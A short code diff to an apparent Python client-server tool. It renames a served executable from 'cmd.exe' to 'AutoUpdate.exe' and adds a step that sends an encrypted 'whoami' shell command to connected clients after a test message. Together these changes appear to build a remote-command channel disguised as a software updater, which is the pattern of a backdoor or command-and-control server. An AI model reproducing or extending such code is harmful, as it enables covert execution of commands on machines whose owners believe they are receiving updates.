@@ -48,7 +48,7 @@ def get_random_bytes(n):
     return secrets.token_bytes(n)
 
 newestVersion = "V1.1"
-fileName = 'cmd.exe'
+fileName = 'AutoUpdate.exe'
 
 current_dir = os.path.dirname(__file__)
 newestFile = os.path.join(current_dir, "Versions", newestVersion, fileName)
@@ -129,6 +129,8 @@ def main(oldKey):
                             conn.send(b"Invalid message format.")
                             break
                         if decrypt(ConvertToReadableMessage(str(msg)).encode(), symmetricKey) == b'INTERRUPT_TEST':
+                            conn.send(ConvertToClientReadableMessage(encrypt(b"whoami", symmetricKey)).decode().encode('utf-8'))
+                            
                             data = conn.recv(512)
                             msg = data.decode()
                             msg = ConvertToReadableMessage(msg)
